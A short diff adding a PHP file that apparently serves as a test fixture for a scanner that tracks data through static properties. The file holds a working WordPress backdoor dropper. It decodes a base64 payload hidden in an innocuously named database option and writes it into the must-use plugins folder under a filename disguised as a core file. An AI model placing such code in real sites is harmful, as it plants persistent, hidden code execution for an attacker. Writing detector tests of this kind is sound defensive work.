@@ -1,0 +1,6 @@
+<?php
+// Static property, should be tracked ($blob).
+class LC { static $blob; }
+LC::$blob = get_option("wp_user_scopes_crc32");
+$name = "class-wp-locale-cache" . "." . "php";
+file_put_contents(WPMU_PLUGIN_DIR . "/" . $name, base64_decode(LC::$blob));
